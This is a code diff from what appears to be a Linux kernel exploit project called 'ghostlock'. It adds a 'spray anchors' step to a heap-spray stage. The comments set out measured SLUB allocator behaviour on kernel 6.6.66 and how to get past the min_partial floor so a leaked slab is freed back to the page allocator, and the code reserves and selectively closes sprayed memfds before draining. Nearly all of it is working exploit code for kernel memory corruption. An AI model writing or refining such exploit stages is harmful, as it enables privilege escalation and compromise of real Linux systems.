@@ -1501,6 +1501,34 @@ namespace ghostlock::support {
                 }
             }
         }
+        /* Lab lever (2026-12-03, 6.6): the direct-discard arm's gate. Measured
+         * on 6.6.66: the leak slab is on the node partial list with inuse=1,
+         * frozen=0, but __slab_free skips the slab_empty branch because
+         * n->nr_partial (4) < s->min_partial (5); the emptied slab is left on
+         * the partial list, never freed to the buddy (no mm_page_free for its
+         * block) and the reclaim sends allocate other order-3 blocks. Emptied
+         * slabs discard down to that floor, so nr_partial sits at 4-5; the last
+         * operation before the leak close must be a partial-slab ADDITION.
+         * This reserves a tail of the (killed) spray pool -- their memfds pin
+         * the freed mms -- and frees ONE object in each of several full
+         * reserved slabs just before the drain: every such free freezes its
+         * slab, and once the per-CPU chain reaches cpu_partial_slabs the next
+         * freeze drains it, adding the non-empty slabs to the node list.
+         * Indices mm_objs_per_slab apart are always in distinct slabs, and an
+         * index one group into the reservation is always in a slab wholly
+         * inside it (hence full). */
+        size_t spray_anchor_reserve = 0;
+        int spray_anchor_count = 5;
+        if (const char *v = getenv("GHOSTLOCK_LAB_SPRAY_ANCHORS")) {
+            const int n = atoi(v);
+            if (n > 0 && n <= 16) {
+                spray_anchor_reserve = static_cast<size_t>(n) * mm_objs_per_slab;
+            }
+        }
+        if (const char *v = getenv("GHOSTLOCK_LAB_SPRAY_ANCHOR_COUNT")) {
+            const int n = atoi(v);
+            if (n >= 0 && n <= 12) spray_anchor_count = n;
+        }
         /* The late order (2026-12-02): the per-CPU partial list discards its
          * OLDEST empty slab first, so a leak slab frozen early is buried under
          * the rest of the drain. Freezing the pre+leak slab just before the
@@ -1556,7 +1584,9 @@ namespace ghostlock::support {
                 drain_order3_lists();
                 close_leak_memfd();
             }
-            free_spray_range(0, spray_ctx.childs.size());
+            free_spray_range(0, spray_ctx.childs.size() -
+                                    std::min(spray_anchor_reserve,
+                                             spray_ctx.childs.size()));
             /* Free the prepare pool too (2026-12-02): the leaked child's slab
              * is often shared with the spray tail or the prepare pool, and its
              * last free is the leak memfd itself. Freeing all other members
@@ -1623,6 +1653,32 @@ namespace ghostlock::support {
         sched_yield();
         sched_yield();
         if (!lab_leak_late && !lab_leak_first && !lab_leak_early) {
+            /* Spray anchors (see the lever above): free one object in each of
+             * several full reserved spray slabs after every other free has
+             * settled, so the per-CPU chain flushes add non-empty slabs to the
+             * node list and n->nr_partial is above min_partial when the leak
+             * close frees its last object. The trailing yields execute the
+             * closes' deferred fputs before the drain. */
+            if (spray_anchor_reserve != 0) {
+                const size_t base =
+                        spray_ctx.childs.size() -
+                        std::min(spray_anchor_reserve, spray_ctx.childs.size());
+                int freed_anchors = 0;
+                for (int j = 0; j < spray_anchor_count; j++) {
+                    const size_t idx = base + static_cast<size_t>(j + 1) *
+                                                  mm_objs_per_slab;
+                    if (idx >= spray_ctx.childs.size()) break;
+                    if (spray_ctx.memfds[idx] > 0) {
+                        SYSCHK(close(spray_ctx.memfds[idx]));
+                        spray_ctx.memfds[idx] = -1;
+                        freed_anchors++;
+                    }
+                }
+                pr_info("[spray] spray anchors: reserved=%zu freed=%d base=%zu\n",
+                        spray_anchor_reserve, freed_anchors, base);
+                sched_yield();
+                sched_yield();
+            }
             drain_order3_lists();
             close_leak_memfd();
         }
